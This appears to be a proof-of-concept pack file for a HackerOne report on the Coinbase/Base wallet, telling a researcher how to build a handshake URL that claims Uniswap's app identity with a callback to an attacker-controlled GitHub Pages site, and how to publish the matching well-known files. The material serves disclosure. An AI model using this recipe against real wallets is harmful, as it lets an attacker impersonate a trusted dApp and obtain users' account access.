@@ -1,0 +1,120 @@
+HANDSHAKE URL — HackerOne #4236955 (R2-MWP-01), live verification
+================================================================
+Status: TEMPLATE — the exact URL is generated fresh on the starter page
+(index.html) at the moment Tuan taps the button, because every handshake
+carries a fresh keypair (sender), a fresh uuid and a fresh timestamp.
+Do NOT copy a URL from this file and reuse it later: the wallet will
+reject a replayed handshake (new session keys are generated per attempt).
+
+How the URL is built (verified from the public SDK, see LIMITATIONS.md)
+------------------------------------------------------------------------
+Web form (spec/messages.md + spec/messages-example.md):
+  https://go.cb-w.com/wsegue?p=<base64(JSON message), URL-encoded>
+Fallback host (same message, same p):
+  https://wallet.coinbase.com/wsegue?p=<base64(JSON message), URL-encoded>
+
+The JSON message (handshake — NOT encrypted, spec/encryption.md):
+{
+  "version": "1.0.3",
+  "sender": "<base64 of the X.509/SPKI encoding of the starter page's fresh ECDH P-256 public key>",
+  "content": {
+    "handshake": {
+      "appId": "com.uniswap.app",
+      "callback": "https://untunge.github.io/",
+      "initialActions": [
+        { "method": "eth_requestAccounts", "paramsJson": "{}", "optional": false }
+      ]
+    }
+  },
+  "timestamp": <epoch milliseconds, e.g. 1795790000000>,
+  "callbackUrl": "https://untunge.github.io/",
+  "uuid": "<random UUID v4>"
+}
+
+- appId "com.uniswap.app" is the VICTIM example from the PoC — the dApp
+  whose identity is being claimed. It is NOT our app.
+- callback / callbackUrl "https://untunge.github.io/" is the free
+  GitHub Pages subdomain used in this variant (Tuan's GitHub account
+  Untunge). If Tuan uses a different HTTPS domain he controls,
+  replace it in index.html (CONFIG.callback) AND in the well-known
+  files' host AND in the draft reply — all three must match.
+- sender changes on every page load (fresh keypair). uuid and timestamp
+  also change. That is by design: the page shows the exact URL on screen
+  so it is visible in the recording.
+- Base64 is STANDARD base64 (+, /, = padding), then the whole p value is
+  URL-encoded (so "=" becomes %3D). This matches the spec example, whose
+  p value ends in %3D%3D.
+
+How to read the URL back (to paste it into the HackerOne reply)
+----------------------------------------------------------------
+1. On the starter page, tap "Copy handshake URL" before tapping "Open".
+2. Or, after the run, decode it in a terminal:
+     python3 -c "import sys,urllib.parse,base64,json;print(json.dumps(json.loads(base64.b64decode(urllib.parse.unquote(sys.argv[1]))),indent=2))" '<the p value>'
+3. The page also prints the decoded JSON on screen (textarea "Message JSON").
+
+Well-known files the wallet fetches from the callback host
+----------------------------------------------------------
+Android (assetlinks.json — the check that matters on Tuan's phone):
+  GET https://untunge.github.io/.well-known/assetlinks.json
+  Expected (after the fingerprint placeholder is filled in):
+  [{"relation":["delegate_permission/common.handle_all_urls"],
+    "target":{"namespace":"android_app","package_name":"com.uniswap.app",
+              "sha256_cert_fingerprints":["<CALLER fingerprint, see below>"]}}]
+  curl check (must return HTTP 200, Content-Type: application/json):
+    curl -s -i https://untunge.github.io/.well-known/assetlinks.json
+
+iOS (apple-app-site-association — NOT demoable from an Android phone;
+included so the same domain also satisfies the iOS branch):
+  GET https://untunge.github.io/.well-known/apple-app-site-association
+  (fallback: GET https://untunge.github.io/apple-app-site-association)
+  Expected: {"applinks":{"apps":[],"details":[
+    {"appID":"ATTACKER01.com.uniswap.app","paths":["*"]}]}}
+  curl check:
+    curl -s -i https://untunge.github.io/.well-known/apple-app-site-association
+
+WHICH fingerprint goes into assetlinks.json? (read this before deploying)
+--------------------------------------------------------------------------
+The Android check compares the fingerprint against the signatures of the
+app that LAUNCHED the wallet (the "caller", activity.callingPackage —
+see LIMITATIONS.md, open question #1). The file in this pack therefore
+ships with the placeholder REPLACE-ME-WITH-CALLER-FINGERPRINT. Fill it
+with the SHA-256 fingerprint (32 bytes, colon-separated uppercase hex)
+of whichever app actually launches the wallet on Tuan's phone:
+
+  Option A — the handshake is started from a web page in Chrome (the
+  primary path in this pack): the caller is the browser. Get Chrome's
+  signing-certificate SHA-256 fingerprint on the phone with a free
+  APK-info app from Google Play (search "APK signature" / "App Manager":
+  open the app, find Chrome (com.android.chrome), open "Signatures" /
+  "Certificate", copy the SHA-256 value). It is the same value on every
+  Chrome install (Google's release key).
+
+  Option B — the handshake is started from a tiny native starter app
+  (fallback, see LIMITATIONS.md): the caller is that app. Get its
+  fingerprint from its own keystore:
+    keytool -list -v -keystore <your keystore> -alias <alias>
+  or, for an installed APK:
+    apksigner verify --print-certs <app.apk>
+
+  If the first recording shows "not verified" in the Base app, the most
+  likely cause is the wrong fingerprint in this file. That result is
+  still useful evidence (it proves the check ran) — record it, then
+  retry with the other fingerprint. Do NOT edit the file mid-recording;
+  stop, fix, start a new recording.
+
+Deploy checklist (GitHub Pages — full steps in DEPLOY-GITHUB-PAGES.md)
+------------------------------------------------------------------------
+[ ] 1. Repo publik `untunge.github.io` di akun Untunge, berisi SEMUA
+       file folder ini di root repo: index.html, .nojekyll,
+       .well-known/assetlinks.json (fingerprint SUDAH diisi — lihat di
+       atas), .well-known/apple-app-site-association (juga copy ke
+       /apple-app-site-association di root repo).
+[ ] 2. Pages aktif dari branch main; tunggu beberapa menit sampai
+       https://untunge.github.io/ bisa dibuka.
+[ ] 3. Verify with the curl commands above (200 + correct body) from a
+       network that is NOT the phone, then once more from the phone's
+       browser (open the URLs and confirm the content shows).
+[ ] 5. Confirm the page loads over HTTPS on the phone and shows a fresh
+       handshake URL (WebCrypto needs a secure context).
+[ ] 6. Confirm the Base app is updated to the latest version from
+       Google Play before recording.
